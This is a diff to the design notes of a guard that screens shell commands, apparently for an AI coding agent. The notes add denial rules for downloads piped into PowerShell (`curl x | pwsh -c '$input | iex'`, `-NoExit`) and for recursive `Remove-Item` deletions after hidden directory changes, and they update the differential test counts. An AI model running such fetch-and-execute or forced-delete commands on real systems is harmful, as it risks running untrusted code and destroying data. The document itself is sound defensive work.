@@ -446,8 +446,9 @@ Downloaded code that rule 6 lets through:
 - `curl x | pwsh -c '$input | iex'`: a script that runs its input itself. Whether
   `powershell` and `pwsh` run their input is read by their own option tables (that of 5.1
   too for `powershell`; the line as written, trimmed and, with the Bash tool, as Git Bash
-  hands it over): `-Command -`, `-File -`, a first word `-` that is no option, or no script
-  at all. A pipe into `powershell -SettingsFile x -` is denied by the table of `pwsh`,
+  hands it over): `-Command -`, `-File -`, a first word `-` that is no option, no script at
+  all, or `-NoExit` (`-noe` and longer), after which the input is run too; that switch is
+  looked for in every word, the script's included (a false denial when a script names it). A pipe into `powershell -SettingsFile x -` is denied by the table of `pwsh`,
   where 5.1 runs no input (a false denial).
 
 Git commands that discard work and are allowed today, without a question:
@@ -538,7 +539,8 @@ Smaller ones, from the same caution:
   unsure too. `cd -`, a bare `cd`, `pushd -n` and a change of directory inside a script
   block (`& { Set-Location .. }`, `ForEach-Object { ... }`), which persists in PowerShell,
   are not followed. Nor, outside the arguments of a command, are a change of directory
-  behind a dot or an assignment (`. cd ..`, `$null = cd ..`), one given its path by the
+  behind a dot or an assignment (`. cd ..`, `$null = cd ..`), the functions `cd..` and `cd\`
+  of PowerShell, which move to the parent and to the root, one given its path by the
   pipeline (`'..' | Set-Location`), a path with its provider prefix
   (`Set-Location FileSystem::C:\Windows`), and a `Push-Location` or `pushd` without a path
   after a change of directory (`Set-Location C:/Windows; Push-Location; Remove-Item
@@ -554,7 +556,9 @@ Smaller ones, from the same caution:
   `$(Write-Output cd)`), and for every command of a pipeline in which a later command has
   such arguments (PowerShell evaluates the arguments of the whole pipeline before its
   first command runs, unless that command is a group:
-  `Remove-Item -Recurse -Force proj | Write-Output (Set-Location ..)`), the guard is not
+  `Remove-Item -Recurse -Force proj | Write-Output (Set-Location ..)`; arguments that go on
+  past a block or inside braces, `Where-Object { 1 } -ea $(cd ..)` and
+  `-ea @{a=1; b=$(cd ..)}.a`, count as one command's), the guard is not
   sure of the directory, so a relative deletion is denied even where it is harmless:
   `(Set-Location sub); Remove-Item -Recurse -Force build`. A command followed by
   one group and then, at the same depth, by another that holds a change of directory
@@ -714,8 +718,8 @@ Differential runs recorded:
 - **The line Git Bash hands to `cmd`, `powershell` and `pwsh`; their input read by their
   own options; a change of directory read by its parameters and by the turns of the Bash
   stack; a change of directory inside a PowerShell group.** Differential run (in-process,
-  on Windows, against 714076e), on the code of the four changes together after round 1 of
-  their review: 6,427 commands
+  on Windows, against 714076e), on the code of the four changes together after round 2 of
+  their review: 6,451 commands
   (every string of the guard tests; the names of `powershell`, `pwsh` and `cmd` by options
   written with `//`, `/`, `-` and `–` and five payloads; four downloads piped to
   `powershell` and `pwsh` by ten options and nine tails, and handed to them by `<( )`;
@@ -726,8 +730,8 @@ Differential runs recorded:
   `default`, `bypassPermissions` and none: no transition from a denial to a pass or a
   question, nor from a question to a pass; every string of the guard tests without
   `powershell`, `pwsh`, `//`, a change of directory or a parenthesis kept its decision and
-  its reason; no legitimate command changed. 6,204 passes became denials and 942 denials
-  changed their reason, all these forms. No call of the run took more than 0.003 s. Not in
+  its reason; no legitimate command changed. 6,255 passes became denials and 942 denials
+  changed their reason, all these forms. No call of the run took more than 0.004 s. Not in
   the corpus, and found in that round: the line as Git Bash hands it over, read in the
   same queue as the readings of the line as given, spent the budget of a later command's
   5.1 reading (a denial became a question past about 42,000 characters); it is now read
